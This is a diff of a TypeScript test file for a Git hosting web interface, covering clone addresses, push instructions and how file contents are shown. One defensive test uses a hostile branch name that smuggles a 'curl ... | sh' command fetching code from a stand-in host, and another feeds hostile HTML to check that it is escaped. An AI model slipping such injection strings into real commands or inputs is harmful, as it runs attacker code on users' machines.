@@ -8,7 +8,7 @@ import { App } from "../app/App.tsx";
 import { Params } from "../app/router.ts";
 import { asMember } from "../pages/testing.member.ts";
 import { viewAddress, viewOf } from "./addresses.ts";
-import { cloneAddresses, commitIdPattern, shellWord, sizeWords } from "./code.ts";
+import { commitIdPattern, shellWord, sizeWords } from "./code.ts";
 import { repositoryListPages, repositorySamplePages, repositoryServerPages } from "./pages.ts";
 import { RepositoriesList } from "./RepositoriesList.tsx";
 import { ServerRepository } from "./ServerRepository.tsx";
@@ -30,6 +30,8 @@ const repository = (extra: object = {}) => ({
   archived: false,
   created_at: "2026-01-01T00:00:00Z",
   updated_at: "2026-01-02T00:00:00Z",
+  clone_https: "https://git.example.com/git/acme/payments.git",
+  clone_ssh: "ssh://git@ssh.example.com:2222/acme/payments.git",
   ...extra,
 });
 const tip = (subject = "Fix the retry") => ({
@@ -81,6 +83,9 @@ const blob = (path: string, extra: object = {}) => ({
   ...extra,
 });
 
+// A line's text, without its number.
+const textOf = (line: HTMLElement) => (line.textContent ?? "").slice(line.querySelector("a")?.textContent?.length ?? 0);
+
 const root = tree([entry("src", "dir"), entry("README.md", "file")]);
 const common: Readonly<Record<string, Reply>> = {
   [`GET ${base}`]: { status: 200, body: repository() },
@@ -122,13 +127,7 @@ describe("the registration", () => {
     expect(viewOf(new URLSearchParams("tab=branches")).tab).toBe("branches");
   });
 
-  it("gives the clone addresses and the sizes in words", () => {
-    expect(
-      cloneAddresses({ origin: "https://git.example.com", hostname: "git.example.com" }, "acme", "payments"),
-    ).toEqual({
-      https: "https://git.example.com/acme/payments.git",
-      ssh: "git@git.example.com:acme/payments.git",
-    });
+  it("gives the sizes in words", () => {
     expect(sizeWords(12)).toBe("12 bytes");
     expect(sizeWords(2048)).toBe("2.0 KiB");
     expect(sizeWords(5 * 1024 * 1024)).toBe("5.0 MiB");
@@ -154,9 +153,9 @@ describe("the header and the clone addresses", () => {
     expect(await screen.findByRole("heading", { level: 1, name: "payments" })).toBeTruthy();
     expect(screen.getByText("Private")).toBeTruthy();
     expect(screen.getByText("Default branch main.")).toBeTruthy();
-    const https = `${window.location.origin}/acme/payments.git`;
+    const https = "https://git.example.com/git/acme/payments.git";
     expect(await screen.findByText(https)).toBeTruthy();
-    expect(screen.getByText(`git@${window.location.hostname}:acme/payments.git`)).toBeTruthy();
+    expect(screen.getByText("ssh://git@ssh.example.com:2222/acme/payments.git")).toBeTruthy();
     fireEvent.click(screen.getByRole("button", { name: "Copy the HTTPS address" }));
     await waitFor(() => expect(written).toEqual([https]));
     expect(await screen.findByText("Copied.")).toBeTruthy();
@@ -196,7 +195,7 @@ describe("the files", () => {
     fireEvent.click(within(inner).getByRole("link", { name: /a\.go/ }));
     const code = await screen.findByRole("region", { name: "Contents of src/a.go" });
     const lines = within(code).getAllByRole("listitem");
-    expect(lines.map((l) => l.textContent)).toEqual(["package a", "", "func F() {}"]);
+    expect(lines.map(textOf)).toEqual(["package a", "", "func F() {}"]);
     expect(screen.getByRole("link", { name: "History of this file" }).getAttribute("href")).toBe(
       "/repositories/payments?tab=commits&path=src%2Fa.go",
     );
@@ -219,7 +218,7 @@ describe("the files", () => {
       [`GET ${base}/blob?path=evil.html`]: { status: 200, body: blob("evil.html", { content: hostile }) },
     });
     const code = await screen.findByRole("region", { name: "Contents of evil.html" });
-    expect(code.textContent).toBe(hostile);
+    expect(within(code).getAllByRole("listitem").map(textOf)).toEqual([hostile]);
     expect(code.querySelector("img, script")).toBeNull();
   });
 
@@ -285,6 +284,32 @@ describe("the files", () => {
   });
 });
 
+describe("an installation that was not told an address", () => {
+  const none = {
+    [`GET ${base}/refs?kind=branch&limit=1`]: { status: 200, body: { items: [] } },
+    [`GET ${base}/refs?kind=tag&limit=1`]: { status: 200, body: { items: [] } },
+  };
+
+  it("shows HTTPS only when it has no SSH address, and derives none", async () => {
+    await open("/repositories/payments", {
+      ...none,
+      [`GET ${base}`]: { status: 200, body: repository({ clone_ssh: undefined }) },
+    });
+    expect(await screen.findByRole("region", { name: "Push over HTTPS" })).toBeTruthy();
+    expect(screen.queryByRole("region", { name: "Push over SSH" })).toBeNull();
+    expect(screen.queryByRole("button", { name: "Copy the SSH address" })).toBeNull();
+  });
+
+  it("says so when it has neither", async () => {
+    await open("/repositories/payments", {
+      ...none,
+      [`GET ${base}`]: { status: 200, body: repository({ clone_https: undefined, clone_ssh: undefined }) },
+    });
+    expect(await screen.findByText(/has not been told the address of its Git/)).toBeTruthy();
+    expect(screen.queryByRole("region", { name: /Push over/ })).toBeNull();
+  });
+});
+
 describe("an empty repository", () => {
   it("says it is empty and how to push to it, with no file list", async () => {
     await open("/repositories/payments", {
@@ -292,8 +317,11 @@ describe("an empty repository", () => {
       [`GET ${base}/refs?kind=tag&limit=1`]: { status: 200, body: { items: [] } },
     });
     expect(await screen.findByRole("heading", { name: "This repository is empty" })).toBeTruthy();
-    const command = screen.getByText(/git push -u origin main/);
-    expect(command.textContent).toContain(`git remote add origin '${window.location.origin}/acme/payments.git'`);
+    const commands = (way: string) => screen.getByRole("region", { name: `Push over ${way}` }).textContent;
+    expect(commands("HTTPS")).toContain("git remote add origin 'https://git.example.com/git/acme/payments.git'");
+    expect(commands("SSH")).toContain("git remote add origin 'ssh://git@ssh.example.com:2222/acme/payments.git'");
+    expect(commands("SSH")).toContain("git push -u origin main");
+    expect(screen.getByRole("link", { name: "SSH keys" }).getAttribute("href")).toBe("/account/ssh-keys");
     expect(screen.queryByRole("list", { name: "Files" })).toBeNull();
     expect(screen.getByRole("heading", { name: "Clone this repository" })).toBeTruthy();
   });
@@ -634,7 +662,7 @@ describe("a command shown on the page", () => {
       [`GET ${base}/refs?kind=branch&limit=1`]: { status: 200, body: { items: [] } },
       [`GET ${base}/refs?kind=tag&limit=1`]: { status: 200, body: { items: [] } },
     });
-    return (await screen.findByText(/git push -u origin/)).textContent ?? "";
+    return (await screen.findAllByText(/git push -u origin/))[0]?.textContent ?? "";
   };
 
   const hostile = ["main;curl$", "{IFS}evil.example/x|sh"].join("");
